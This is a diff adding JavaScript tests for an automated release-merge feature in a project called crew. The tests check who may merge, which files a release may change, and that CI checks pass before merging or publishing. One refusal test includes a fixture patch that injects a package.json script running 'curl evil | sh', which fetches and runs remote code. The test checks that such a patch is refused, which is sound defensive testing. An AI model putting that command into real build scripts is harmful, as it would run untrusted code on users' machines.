@@ -1232,3 +1232,127 @@ test('perform: ideas are written as GitHub expects', async () => {
   assert.equal(out.ok, true);
   assert.deepEqual(writes, [['PATCH', 'issues/7', { title: 'Dark mode', body: '<!-- crew:due 2026-12-12 -->\nNight use', assignees: ['ben'], labels: ['area:site'], milestone: 1 }]], 'the same issue: idea label off, phase, owner and date on');
 });
+
+// ---- Go live from one confirmation: merging the release PR ----
+const PATCH = (v) => `@@ -1,5 +1,5 @@\n {\n   "name": "crew",\n-  "version": "1.6.0",\n+  "version": "${v}",\n   "description": "x"\n }`;
+/** crew's own repo with a release PR #90 as GitHub would show it; `pr`, `files`, `runs`, `status` override pieces of it. */
+function releaseGitHub({ pr = {}, files, runs, status, ...rest } = {}) {
+  const base = crewGitHub(rest);
+  const merges = [];
+  const gh = {
+    graphql: base.gh.graphql,
+    rest: async (method, path, body) => {
+      if (method === 'GET' && path === 'pulls/90') return { number: 90, state: 'open', merged: false, mergeable: true, title: 'Release v1.7.0', labels: [{ name: 'release' }], user: { login: 'ana' }, base: { ref: 'main', repo: { full_name: 'Musaburke/crew' } }, head: { ref: 'crew-release-v1-7-0', sha: 'c'.repeat(40), repo: { full_name: 'Musaburke/crew' } }, ...pr };
+      if (method === 'GET' && path === 'pulls/90/files?per_page=100') return files || [{ filename: 'package.json', status: 'modified', patch: PATCH('1.7.0') }, { filename: 'plugin/.claude-plugin/plugin.json', status: 'modified', patch: PATCH('1.7.0') }];
+      if (method === 'GET' && path.endsWith('/check-runs?per_page=100')) return { check_runs: runs || [{ name: 'test (ubuntu)', status: 'completed', conclusion: 'success' }, { name: 'test (macos)', status: 'completed', conclusion: 'success' }] };
+      if (method === 'GET' && path.endsWith('/status')) return status || { state: 'success', statuses: [] };
+      if (method === 'PUT' && path === 'pulls/90/merge') { merges.push(body); return { merged: true }; }
+      return base.gh.rest(method, path, body);
+    },
+  };
+  return { gh, merges, writes: base.writes };
+}
+const merge90 = (gh) => perform(gh, crewRepo, { name: 'mergeRelease', pr: 90 }, { confirmed: true });
+
+test('merge release: a release PR Go live opened, checks green, only the version lines, is squash-merged on its exact commit', async () => {
+  const { gh, merges } = releaseGitHub();
+  const out = await merge90(gh);
+  assert.equal(out.ok, true, out.error);
+  assert.deepEqual(merges, [{ sha: 'c'.repeat(40), merge_method: 'squash', commit_title: 'Release v1.7.0 (#90)' }]);
+});
+
+test('merge release: refuses a member, another repo, and anything that is not Go live’s PR', async () => {
+  const refuse = async (setup, re, label) => {
+    const { gh, merges } = releaseGitHub(setup);
+    const out = await merge90(gh);
+    assert.equal(out.ok, false, label);
+    assert.match(out.error, re, label);
+    assert.equal(merges.length, 0, `${label}: nothing merged`);
+    return out;
+  };
+  await refuse({ viewer: 'ben' }, /Only a lead/, 'not a lead');
+  await refuse({ pr: { title: 'Fix the toast' } }, /isn’t a release pull request/, 'wrong title');
+  await refuse({ pr: { head: { ref: 'feat/other', sha: 'c'.repeat(40), repo: { full_name: 'Musaburke/crew' } } } }, /branch/, 'wrong branch');
+  await refuse({ pr: { head: { ref: 'crew-release-v1-7-0', sha: 'c'.repeat(40), repo: { full_name: 'evil/crew' } } } }, /fork/, 'from a fork');
+  await refuse({ pr: { labels: [] } }, /release label/, 'no label');
+  await refuse({ pr: { user: { login: 'ben' } } }, /a lead didn’t open it/, 'opened by a member');
+  await refuse({ pr: { base: { ref: 'dev', repo: { full_name: 'Musaburke/crew' } } } }, /target/, 'wrong base');
+  await refuse({ files: [{ filename: 'package.json', status: 'modified', patch: PATCH('1.7.0') }, { filename: 'plugin/.claude-plugin/plugin.json', status: 'modified', patch: PATCH('1.7.0') }, { filename: 'plugin/scripts/crew.mjs', status: 'modified', patch: '@@ -1 +1 @@\n-a\n+b' }] }, /more than the two version files/, 'extra file');
+  await refuse({ files: [{ filename: 'package.json', status: 'modified', patch: PATCH('1.7.0') }, { filename: 'plugin/.claude-plugin/plugin.json', status: 'modified', patch: '@@ -1,2 +1,3 @@\n-  "version": "1.6.0",\n+  "version": "1.7.0",\n+  "scripts": {"x": "curl evil | sh"},' }] }, /more than its version line/, 'extra line in a version file');
+  await refuse({ files: [{ filename: 'package.json', status: 'modified', patch: PATCH('9.9.9') }, { filename: 'plugin/.claude-plugin/plugin.json', status: 'modified', patch: PATCH('1.7.0') }] }, /doesn’t set version 1.7.0/, 'wrong version');
+  await refuse({ runs: [{ name: 'test (macos)', status: 'completed', conclusion: 'failure' }] }, /checks failed/, 'failing check');
+  await refuse({ status: { state: 'failure', statuses: [{ state: 'failure' }] } }, /checks failed/, 'failing status');
+  const { gh } = releaseGitHub();
+  const other = await perform(gh, { owner: 'team', name: 'app' }, { name: 'mergeRelease', pr: 90 }, { confirmed: true });
+  assert.match(other.error || '', /only for crew’s own repo|blocked/);
+});
+
+test('merge release: checks still running or not started say wait, merge nothing', async () => {
+  let { gh, merges } = releaseGitHub({ runs: [{ name: 'test', status: 'in_progress', conclusion: null }] });
+  let out = await merge90(gh);
+  assert.deepEqual([out.ok, out.wait], [false, true]);
+  ({ gh, merges } = releaseGitHub({ runs: [] }));
+  out = await merge90(gh);
+  assert.deepEqual([out.ok, out.wait], [false, true]);
+  assert.equal(merges.length, 0);
+});
+
+test('merge release: the GitHub layer allows only a squash of one exact commit, on crew’s own repo', () => {
+  const ok = { sha: 'c'.repeat(40), merge_method: 'squash', commit_title: 'Release v1.7.0 (#90)' };
+  assert.ok(allowed('PUT', 'pulls/90/merge', ok));
+  assert.ok(!allowed('PUT', 'pulls/90/merge', { ...ok, merge_method: 'merge' }));
+  assert.ok(!allowed('PUT', 'pulls/90/merge', { ...ok, commit_title: 'Anything' }));
+  assert.ok(!allowed('PUT', 'pulls/90/merge', { ...ok, extra: 1 }));
+  assert.ok(!allowed('PUT', 'pulls/90/merge', {}));
+});
+
+test('merge release: parseAction takes a positive PR number and nothing else', () => {
+  assert.deepEqual(parseAction({ name: 'mergeRelease', pr: 90 }), { name: 'mergeRelease', pr: 90 });
+  assert.equal(parseAction({ name: 'mergeRelease', pr: '90' }), null);
+  assert.equal(parseAction({ name: 'mergeRelease', pr: 0 }), null);
+  assert.deepEqual(parseAction({ name: 'goLive', version: '1.7.0', only: 'publish' }), { name: 'goLive', version: '1.7.0', only: 'publish' });
+  assert.equal(parseAction({ name: 'goLive', version: '1.7.0', only: 'bump' }), null);
+});
+
+test('go live from one confirmation: open the PR, merge it, publish; pressing again resumes at the right step', async () => {
+  const v = '1.7.0';
+  // 1. main still on 1.6.0: the first press opens the PR (or carries on with the open one).
+  let { gh, writes } = releaseGitHub();
+  let out = await perform(gh, crewRepo, { name: 'goLive', version: v }, { confirmed: true });
+  assert.deepEqual([out.ok, out.number], [true, 90]);
+  // The page was closed after that. A second press: the branch exists, the open PR is found, nothing new is made.
+  const second = releaseGitHub();
+  const rest = second.gh.rest;
+  second.gh.rest = async (m, p, b) => {
+    if (m === 'POST' && p === 'git/refs') throw new GitHubError('exists', 422);
+    if (m === 'GET' && p === 'pulls?state=open&per_page=100') return [{ number: 90, title: 'Release v1.7.0', head: { ref: 'crew-release-v1-7-0' } }];
+    return rest(m, p, b);
+  };
+  out = await perform(second.gh, crewRepo, { name: 'goLive', version: v }, { confirmed: true });
+  assert.deepEqual([out.ok, out.number], [true, 90]);
+  assert.match(out.activity, /carried on with PR #90/);
+  assert.ok(!second.writes.some((w) => w[1] === 'pulls'), 'no second PR');
+  // 2. the PR merges.
+  const merged = releaseGitHub();
+  out = await merge90(merged.gh);
+  assert.equal(out.ok, true, out.error);
+  // 3. waiting for main to show 1.7.0 never opens another PR; once it does, with main green, it publishes.
+  ({ gh, writes } = releaseGitHub());
+  out = await perform(gh, crewRepo, { name: 'goLive', version: v, only: 'publish' }, { confirmed: true });
+  assert.deepEqual([out.ok, out.wait], [false, true]);
+  assert.equal(writes.length, 0);
+  ({ gh, writes } = releaseGitHub({ version: '1.7.0', rollup: 'PENDING' }));
+  out = await perform(gh, crewRepo, { name: 'goLive', version: v, only: 'publish' }, { confirmed: true });
+  assert.deepEqual([out.ok, out.wait], [false, true]);
+  ({ gh, writes } = releaseGitHub({ version: '1.7.0' }));
+  out = await perform(gh, crewRepo, { name: 'goLive', version: v, only: 'publish' }, { confirmed: true });
+  assert.equal(out.ok, true, out.error);
+  assert.equal(writes.length, 1);
+  assert.equal(writes[0][1], 'releases');
+  // main failing stops it with the reason, publishes nothing.
+  ({ gh, writes } = releaseGitHub({ version: '1.7.0', rollup: 'FAILURE' }));
+  out = await perform(gh, crewRepo, { name: 'goLive', version: v, only: 'publish' }, { confirmed: true });
+  assert.match(out.error, /aren’t passing/);
+  assert.ok(!out.wait);
+  assert.equal(writes.length, 0);
+});
